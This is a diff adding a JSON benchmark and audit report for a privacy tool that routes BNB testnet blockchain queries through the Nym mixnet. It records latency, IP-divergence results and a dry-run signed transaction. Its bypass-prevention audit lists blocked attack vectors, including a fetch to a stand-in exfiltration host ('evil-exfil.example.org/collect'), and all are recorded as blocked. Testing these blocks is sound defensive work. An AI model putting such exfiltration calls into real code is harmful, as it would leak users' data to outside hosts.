@@ -1,0 +1,390 @@
+{
+  "schemaVersion": "1.0.0",
+  "projectName": "MixGuard BNB Agent",
+  "generatedAt": "2026-12-20T01:49:48.876Z",
+  "measurementKind": "REAL_NYM_MIXNET_LIVE",
+  "transportMode": "REAL_NYM_MIXNET",
+  "nodeVersion": "v24.18.0",
+  "mixnetTunnel": {
+    "package": "@nymproject/mix-fetch@3.1.2",
+    "state": "ready",
+    "startupLatencyMs": 17383,
+    "coverTrafficEnabled": true,
+    "poissonTrafficEnabled": true,
+    "forceTls": true
+  },
+  "sourceIpComparison": {
+    "echoService": "https://api.ipify.org?format=json",
+    "mixnetExitIp": "194.182.172.173",
+    "mixnetEchoLatencyMs": 7042,
+    "clearnetBaselineIp": "34.4.213.xxx",
+    "clearnetEchoLatencyMs": 1102,
+    "ipDiverged": true,
+    "note": "Verified: destination echo service saw Nym IPR exit IP instead of clearnet IP."
+  },
+  "networkFlowCoverage": {
+    "totalApplicationFlows": 5,
+    "mixnetCoveredFlows": 5,
+    "coveragePercent": 100,
+    "flows": [
+      {
+        "id": "bsc_rpc_query",
+        "name": "BSC Testnet RPC & BEP-20 Read Query",
+        "category": "onchain-rpc",
+        "defaultEndpoint": "https://bsc-testnet-rpc.publicnode.com",
+        "route": "nym-mixnet",
+        "bnbStackUsed": [
+          "viem/chains (bscTestnet)",
+          "BSC JSON-RPC (eth_blockNumber, eth_gasPrice, eth_getBalance, eth_call)",
+          "BEP-20 ABI"
+        ],
+        "privacyBenefit": "Prevents RPC providers from linking queried BNB addresses and token balances to the user or agent IP."
+      },
+      {
+        "id": "bsc_private_tx_builder",
+        "name": "Offline EIP-155 / EIP-712 Signing & Private Tx Simulation",
+        "category": "tx-simulation",
+        "defaultEndpoint": "https://bsc-testnet-rpc.publicnode.com",
+        "route": "nym-mixnet",
+        "bnbStackUsed": [
+          "EIP-155 (chainId 97)",
+          "EIP-712 Typed Data",
+          "eth_getTransactionCount",
+          "eth_estimateGas",
+          "viem local signer"
+        ],
+        "privacyBenefit": "Isolates nonce lookup, gas estimation, and raw transaction broadcast metadata from the signing machine IP."
+      },
+      {
+        "id": "agent_contract_intel",
+        "name": "AI Agent Contract Bytecode & Gas Intelligence",
+        "category": "agent-intel",
+        "defaultEndpoint": "https://bsc-testnet-rpc.publicnode.com",
+        "route": "nym-mixnet",
+        "bnbStackUsed": [
+          "eth_getCode",
+          "eth_gasPrice",
+          "BEP-20 introspection",
+          "MCP stdio Agent Tool"
+        ],
+        "privacyBenefit": "Hides which smart contracts and trading strategies an autonomous BNB Chain agent is inspecting."
+      },
+      {
+        "id": "bnb_defi_oracle_price",
+        "name": "Off-Chain BNB/USD Oracle Quote (DeFiLlama)",
+        "category": "offchain-oracle",
+        "defaultEndpoint": "https://coins.llama.fi/prices/current/coingecko:binancecoin",
+        "route": "nym-mixnet",
+        "bnbStackUsed": [
+          "BNB native gas-to-USD valuation for BSC transaction policy"
+        ],
+        "privacyBenefit": "Stops off-chain market data APIs from correlating price-check timestamps with subsequent on-chain BSC transactions."
+      },
+      {
+        "id": "source_ip_echo",
+        "name": "Source-IP Egress Verification Probe",
+        "category": "ip-verification",
+        "defaultEndpoint": "https://api.ipify.org?format=json",
+        "route": "nym-mixnet",
+        "bnbStackUsed": [
+          "Positive routing proof per Nym integration guide"
+        ],
+        "privacyBenefit": "Proves outbound requests exit via a Nym IPR gateway rather than the host clearnet IP."
+      }
+    ],
+    "clearnetExceptions": [
+      {
+        "id": "nym-directory-and-entry-gateway",
+        "endpoint": "https://validator.nymtech.net/* & wss://<nym-entry-gateway>:9001",
+        "direction": "outbound-encrypted-outer",
+        "classification": "clearnet-exception",
+        "reason": "Required bootstrap directory lookup and outer WebSocket tunnel to the Nym entry gateway.",
+        "dataExposed": "Observer sees connection to Nym network and Sphinx packet timing/volume; cannot see destination host, RPC method, or wallet address.",
+        "mitigation": "forceTls: true, 3-hop Sphinx onion encryption, Poisson pacing, and Nym cover traffic remain enabled by default."
+      },
+      {
+        "id": "local-loopback-ipc",
+        "endpoint": "stdio / 127.0.0.1 (optional local nym-socks5-client)",
+        "direction": "loopback-local",
+        "classification": "clearnet-exception",
+        "reason": "Local MCP stdio communication or optional local nym-socks5-client daemon socket.",
+        "dataExposed": "None on external networks; never leaves host loopback interface.",
+        "mitigation": "Bound strictly to 127.0.0.1 or process stdio; remote IP literals are blocked by MixGuard."
+      },
+      {
+        "id": "benchmark-direct-baseline",
+        "endpoint": "Selected benchmark URLs ONLY when --allow-direct-baseline is explicitly passed",
+        "direction": "opt-in-benchmark-only",
+        "classification": "clearnet-exception",
+        "reason": "Required by the hackathon routing report to compare Direct Clearnet vs Nym Mixnet source IP and latency.",
+        "dataExposed": "Host clearnet IP during the benchmark baseline phase only.",
+        "mitigation": "Disabled by default in all normal agent/MCP operations; explicitly suspended only during the labeled baseline probe."
+      }
+    ]
+  },
+  "flowBenchmarks": [
+    {
+      "flowId": "bsc_rpc_query",
+      "flowName": "Flow 1: BSC Testnet RPC & BEP-20 Query",
+      "endpoint": "https://bsc-testnet-rpc.publicnode.com",
+      "mixnet": {
+        "samplesMs": [
+          12596,
+          1024,
+          924
+        ],
+        "count": 3,
+        "minMs": 924,
+        "p50Ms": 1024,
+        "p95Ms": 12596,
+        "p99Ms": 12596,
+        "meanMs": 4848,
+        "maxMs": 12596
+      },
+      "clearnetBaseline": {
+        "samplesMs": [
+          1228,
+          399,
+          374
+        ],
+        "count": 3,
+        "minMs": 374,
+        "p50Ms": 399,
+        "p95Ms": 1228,
+        "p99Ms": 1228,
+        "meanMs": 667,
+        "maxMs": 1228
+      },
+      "overheadMs": 625,
+      "overheadRatio": 2.57,
+      "sampleOutput": {
+        "flow": "bsc_rpc_query",
+        "rpcUrl": "https://bsc-testnet-rpc.publicnode.com",
+        "chainId": 97,
+        "blockNumber": "149491831",
+        "gasPriceGwei": "0.1",
+        "address": "0x000000000000000000000000000000000000dEaD",
+        "bnbBalance": "56878.446888380214090325",
+        "token": {
+          "address": "0xae13d989daC2f0dEbFf460aC112a837C89BAa7cd",
+          "name": "Wrapped BNB",
+          "symbol": "WBNB",
+          "decimals": 18,
+          "totalSupply": "277767.448825301202309666",
+          "holderBalance": "0.524194325036432554"
+        },
+        "latencyMs": 924
+      }
+    },
+    {
+      "flowId": "bsc_private_tx_builder",
+      "flowName": "Flow 2: Offline EIP-155 Signing & Private Tx Simulation",
+      "endpoint": "https://bsc-testnet-rpc.publicnode.com",
+      "mixnet": {
+        "samplesMs": [
+          1038,
+          946,
+          981
+        ],
+        "count": 3,
+        "minMs": 946,
+        "p50Ms": 981,
+        "p95Ms": 1038,
+        "p99Ms": 1038,
+        "meanMs": 988,
+        "maxMs": 1038
+      },
+      "clearnetBaseline": {
+        "samplesMs": [
+          485,
+          395,
+          390
+        ],
+        "count": 3,
+        "minMs": 390,
+        "p50Ms": 395,
+        "p95Ms": 485,
+        "p99Ms": 485,
+        "meanMs": 423,
+        "maxMs": 485
+      },
+      "overheadMs": 586,
+      "overheadRatio": 2.48,
+      "sampleOutput": {
+        "flow": "bsc_private_tx_builder",
+        "chainId": 97,
+        "rpcUrl": "https://bsc-testnet-rpc.publicnode.com",
+        "signerAddress": "0x90A0cf80F11a5D21D4b3976794577d668baB5796",
+        "ephemeralAccount": true,
+        "recipient": "0x000000000000000000000000000000000000dEaD",
+        "valueBnb": "0.0001",
+        "nonce": 0,
+        "gasPriceGwei": "0.1",
+        "estimatedGas": "21000",
+        "signedTxHex": "0xf86a808405f5e10082520894000000000000000000000000000000000000dead865af3107a40008081e6a0141186719e0048dfad94de946443f3285bcf31378adaa441c49fe4211c64fb1ba029f1484f45178b23a0e5c5afe731813821122c02ad3a1c468fa12bf9574ca47f",
+        "recoveredSigner": "0x90A0cf80F11a5D21D4b3976794577d668baB5796",
+        "signatureValid": true,
+        "broadcastMode": "dry-run",
+        "latencyMs": 981
+      }
+    },
+    {
+      "flowId": "agent_contract_intel",
+      "flowName": "Flow 3: AI Agent Contract Bytecode & Gas Intelligence",
+      "endpoint": "https://bsc-testnet-rpc.publicnode.com",
+      "mixnet": {
+        "samplesMs": [
+          7690,
+          3206,
+          3494
+        ],
+        "count": 3,
+        "minMs": 3206,
+        "p50Ms": 3494,
+        "p95Ms": 7690,
+        "p99Ms": 7690,
+        "meanMs": 4797,
+        "maxMs": 7690
+      },
+      "clearnetBaseline": {
+        "samplesMs": [
+          1624,
+          699,
+          670
+        ],
+        "count": 3,
+        "minMs": 670,
+        "p50Ms": 699,
+        "p95Ms": 1624,
+        "p99Ms": 1624,
+        "meanMs": 998,
+        "maxMs": 1624
+      },
+      "overheadMs": 2795,
+      "overheadRatio": 5,
+      "sampleOutput": {
+        "flow": "agent_contract_intel",
+        "chainId": 97,
+        "contractAddress": "0xae13d989daC2f0dEbFf460aC112a837C89BAa7cd",
+        "isContract": true,
+        "bytecodeBytes": 3124,
+        "tokenSymbol": "WBNB",
+        "tokenName": "Wrapped BNB",
+        "gasPriceGwei": "0.1",
+        "bnbPriceUsd": 452.18,
+        "estimatedSimpleTransferUsd": "0.000950",
+        "decision": {
+          "verdict": "SAFE_STANDARD_BEP20",
+          "recommendedGasTier": "standard",
+          "rationale": "Verified live BSC contract (3124 bytes) implementing BEP-20 metadata (Wrapped BNB / WBNB); gas at 0.100 gwei."
+        },
+        "latencyMs": 3494
+      }
+    },
+    {
+      "flowId": "bnb_defi_oracle_price",
+      "flowName": "Flow 4: Off-Chain BNB/USD Oracle Quote (DeFiLlama)",
+      "endpoint": "https://coins.llama.fi/prices/current/coingecko:binancecoin",
+      "mixnet": {
+        "samplesMs": [
+          945,
+          646,
+          878
+        ],
+        "count": 3,
+        "minMs": 646,
+        "p50Ms": 878,
+        "p95Ms": 945,
+        "p99Ms": 945,
+        "meanMs": 823,
+        "maxMs": 945
+      },
+      "clearnetBaseline": {
+        "samplesMs": [
+          239,
+          243,
+          250
+        ],
+        "count": 3,
+        "minMs": 239,
+        "p50Ms": 243,
+        "p95Ms": 250,
+        "p99Ms": 250,
+        "meanMs": 244,
+        "maxMs": 250
+      },
+      "overheadMs": 635,
+      "overheadRatio": 3.61,
+      "sampleOutput": {
+        "flow": "bnb_defi_oracle_price",
+        "endpoint": "https://coins.llama.fi/prices/current/coingecko:binancecoin",
+        "symbol": "BNB",
+        "priceUsd": 452.18,
+        "confidence": 0.999,
+        "timestamp": 1797731366,
+        "latencyMs": 878
+      }
+    }
+  ],
+  "bypassPreventionAudit": {
+    "totalChecks": 5,
+    "passedChecks": 5,
+    "directSocketBypassesObserved": 0,
+    "allPassed": true,
+    "tests": [
+      {
+        "id": "direct_clearnet_fetch_blocked",
+        "name": "Direct Clearnet fetch() Bypass",
+        "attackVector": "globalThis.fetch('https://bsc-testnet-rpc.publicnode.com')",
+        "expectedOutcome": "Blocked with DIRECT_FETCH_BYPASS_BLOCKED",
+        "passed": true,
+        "reasonCode": "DIRECT_FETCH_BYPASS_BLOCKED",
+        "detail": "[MixGuard:DIRECT_FETCH_BYPASS_BLOCKED] Direct clearnet fetch to routed host \"bsc-testnet-rpc.publicnode.com\" is blocked; route via MixGuardTransport (target=https://bsc-testnet-rpc.publicnode.com)"
+      },
+      {
+        "id": "plaintext_http_blocked",
+        "name": "Plaintext HTTP Downgrade Attempt",
+        "attackVector": "transport.fetch(\"http://bsc-testnet-rpc.publicnode.com\")",
+        "expectedOutcome": "Blocked with PLAINTEXT_HTTP_FORBIDDEN",
+        "passed": true,
+        "reasonCode": "PLAINTEXT_HTTP_FORBIDDEN",
+        "detail": "[MixGuard:PLAINTEXT_HTTP_FORBIDDEN] Plaintext HTTP rejected; HTTPS is required over Nym mixnet IPR exits (target=http://bsc-testnet-rpc.publicnode.com)"
+      },
+      {
+        "id": "ipv6_literal_blocked",
+        "name": "IPv6 Literal Bypass Attempt",
+        "attackVector": "transport.fetch(\"https://[2606:4700:4700::1111]/dns-query\")",
+        "expectedOutcome": "Blocked with IPV6_FORBIDDEN",
+        "passed": true,
+        "reasonCode": "IPV6_FORBIDDEN",
+        "detail": "[MixGuard:IPV6_FORBIDDEN] IPv6 literal targets are blocked by MixGuard (target=https://[2606:4700:4700::1111]/dns-query)"
+      },
+      {
+        "id": "unauthorized_host_blocked",
+        "name": "Unauthorized Domain Exfiltration",
+        "attackVector": "transport.fetch(\"https://evil-exfil.example.org/collect\")",
+        "expectedOutcome": "Blocked with HOST_NOT_ALLOWLISTED",
+        "passed": true,
+        "reasonCode": "HOST_NOT_ALLOWLISTED",
+        "detail": "[MixGuard:HOST_NOT_ALLOWLISTED] Host \"evil-exfil.example.org\" is not in the MixGuard routed allowlist (target=https://evil-exfil.example.org/collect)"
+      },
+      {
+        "id": "tunnel_down_fail_closed",
+        "name": "Tunnel-Down Fail-Closed Protection",
+        "attackVector": "disconnectedTransport.fetch(BSC_TESTNET_RPC)",
+        "expectedOutcome": "Fails closed with TUNNEL_NOT_READY and 0 clearnet sockets",
+        "passed": true,
+        "reasonCode": "TUNNEL_NOT_READY",
+        "detail": "[MixGuard:TUNNEL_NOT_READY] Mixnet tunnel is not ready (state=uninitialized); failing closed without clearnet fallback (target=https://bsc-testnet-rpc.publicnode.com)"
+      }
+    ]
+  },
+  "bnbStackProof": {
+    "chain": "BNB Smart Chain Testnet (chainId 97)",
+    "eip155SignatureVerified": true,
+    "eip712IntentVerified": true,
+    "bep20ContractVerified": "WBNB (0xae13d989daC2f0dEbFf460aC112a837C89BAa7cd)",
+    "sampleBlockNumber": "149491831"
+  },
+  "summaryVerdict": "PASS"
+}
